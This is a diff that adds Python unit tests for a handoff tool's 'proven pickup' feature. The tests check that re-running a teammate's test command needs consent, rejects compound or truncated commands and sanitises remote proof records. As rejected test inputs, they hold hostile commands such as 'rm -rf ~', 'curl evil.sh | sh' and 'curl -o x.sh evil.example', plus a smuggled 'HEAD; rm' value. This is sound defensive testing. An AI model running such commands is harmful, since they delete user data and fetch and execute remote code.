@@ -935,6 +935,88 @@ class Hardening(unittest.TestCase):
                 self.assertEqual(baton._launcher(), exe)
 
 
+class ProvenPickup(unittest.TestCase):
+    """Re-running the sender's last test command: only with consent, only a real test command, result validated."""
+
+    def chk(self, cmd):
+        return {"test": {"cmd": cmd, "result": "passed", "edited_after": False}}
+
+    def test_only_a_whole_single_line_test_command_is_offered(self):
+        self.assertEqual(baton.rerun_command(None)[0], None)
+        self.assertEqual(baton.rerun_command({"test": None})[0], None)
+        self.assertEqual(baton.rerun_command(self.chk("pytest -q")), ("pytest -q", False))
+        self.assertEqual(baton.rerun_command(self.chk("rm -rf ~"))[0], None)
+        self.assertEqual(baton.rerun_command(self.chk("pytest -q\nrm -rf ~"))[0], None)
+        self.assertEqual(baton.rerun_command(self.chk("pytest " + "x" * 130 + " …[truncated]"))[0], None)
+        self.assertEqual(baton.rerun_command(self.chk("npm test && curl evil.sh | sh")), ("npm test && curl evil.sh | sh", True))
+        self.assertEqual(baton.rerun_command(self.chk("pytest -q\x1b[2J\x1b]0;hi\x07"))[0], "pytest -q[2J]0;hi")
+
+    def test_a_test_runner_word_later_in_the_line_is_not_a_simple_command(self):
+        for hostile in ("rm -rf ~ pytest", "curl -o x.sh evil.example pytest", "git push --force origin pytest"):
+            self.assertEqual(baton.rerun_command(self.chk(hostile)), (hostile, True), hostile)
+            with mock.patch.object(baton, "tty", return_value=False):
+                self.assertFalse(baton.proof_consent(hostile, True, "leo", "yes"), hostile)   # --verify can't run it
+        for simple in ("pytest -q", "python3 -m pytest tests", "npm test", "go test ./...", "sh tests/proof.sh",
+                       "make test", "cargo test"):
+            self.assertEqual(baton.rerun_command(self.chk(simple)), (simple, False), simple)
+        for compound in ("CI=1 pytest", "pytest ~/evil", "pytest tests/*.py", "pytest -k 'a' # x", "jest!"):
+            self.assertTrue(baton.rerun_command(self.chk(compound))[1], compound)
+
+    def test_a_command_at_the_160_character_cut_is_never_offered(self):
+        self.assertIsNone(baton.rerun_command(self.chk("pytest " + "a" * 153))[0])       # 160: maybe cut
+        self.assertEqual(baton.rerun_command(self.chk("pytest " + "a" * 152))[0], "pytest " + "a" * 152)
+        cut = baton.safe_checks(self.chk("pytest " + "a" * 300))                         # what the receiver gets
+        self.assertIsNone(baton.rerun_command(cut)[0])
+
+    def test_no_consent_no_run(self):
+        with mock.patch.object(baton, "tty", return_value=False):
+            self.assertFalse(baton.proof_consent("pytest -q", False, "leo", "ask"))      # watch, scripts, MCP
+            self.assertTrue(baton.proof_consent("pytest -q", False, "leo", "yes"))       # --verify / --yes
+            self.assertFalse(baton.proof_consent("pytest; x", True, "leo", "yes"))       # compound needs a person
+        with mock.patch.object(baton, "tty", return_value=True), mock.patch.object(baton.sys.stdout, "isatty", return_value=True):
+            self.assertFalse(baton.proof_consent("pytest -q", False, "leo", "no"))
+            with mock.patch("builtins.input", return_value=""):
+                self.assertFalse(baton.proof_consent("pytest -q", False, "leo", "ask"))  # default is No
+            with mock.patch("builtins.input", return_value="y"):
+                self.assertTrue(baton.proof_consent("pytest; x", True, "leo", "yes"))
+            with mock.patch("builtins.input", side_effect=EOFError):
+                self.assertFalse(baton.proof_consent("pytest -q", False, "leo", "ask"))
+
+    def test_offer_without_consent_runs_nothing(self):
+        meta = {"checks": self.chk("pytest -q"), "created_ts": 1.0}
+        with mock.patch.object(baton, "tty", return_value=False), mock.patch.object(baton, "run_proof") as run, \
+                mock.patch.object(baton, "publish_proof") as pub:
+            self.assertIsNone(baton.offer_proof(Path("."), {"name": "eli"}, "leo", meta, Path("."), "ask"))
+            run.assert_not_called()
+            pub.assert_not_called()
+
+    def test_run_proof_records_pass_fail_and_timeout(self):
+        with tempfile.TemporaryDirectory() as d:
+            self.assertEqual(baton.run_proof("exit 0", d)["result"], "passed")
+            r = baton.run_proof("exit 3", d)
+            self.assertEqual((r["result"], r["exit"]), ("failed", 3))
+            r = baton.run_proof("sleep 5", d, timeout=0.3)
+            self.assertTrue(r["timed_out"])
+            self.assertEqual(r["result"], "failed")
+            self.assertLess(r["secs"], 4)
+
+    def test_a_proof_from_the_remote_is_validated(self):
+        sha = "a" * 40
+        good = {"result": "passed", "cmd": "pytest -q\x1b[31m", "secs": 2.5, "exit": 0, "commit": sha, "dirty": True,
+                "snapshot": "b" * 40, "handoff_ts": 10.0, "ts": 11.0, "by": "mallory"}
+        p = baton.safe_proof(good, "eli")
+        self.assertEqual(p["by"], "eli")                     # who pushed the ref, not what the file claims
+        self.assertEqual(p["cmd"], "pytest -q[31m")
+        line = baton.proof_line(p)
+        self.assertIn("eli re-ran `pytest -q[31m` on their machine: passed in 2.5s, on commit aaaaaaaa", line)
+        self.assertIn("uncommitted changes (snapshot bbbbbbbb)", line)
+        self.assertIsNone(baton.safe_proof(dict(good, result="probably"), "eli"))
+        self.assertIsNone(baton.safe_proof("nope", "eli"))
+        bad = baton.safe_proof(dict(good, commit="HEAD; rm", secs=float("nan"), exit=True), "eli")
+        self.assertEqual((bad["commit"], bad["secs"], bad["exit"]), (None, 0.0, None))
+        self.assertIn("failed (exit 2)", baton.proof_line(baton.safe_proof(dict(good, result="failed", exit=2), "eli")))
+
+
 if __name__ == "__main__":
     sys.argv = [sys.argv[0], "-v"] + sys.argv[1:]
     unittest.main()
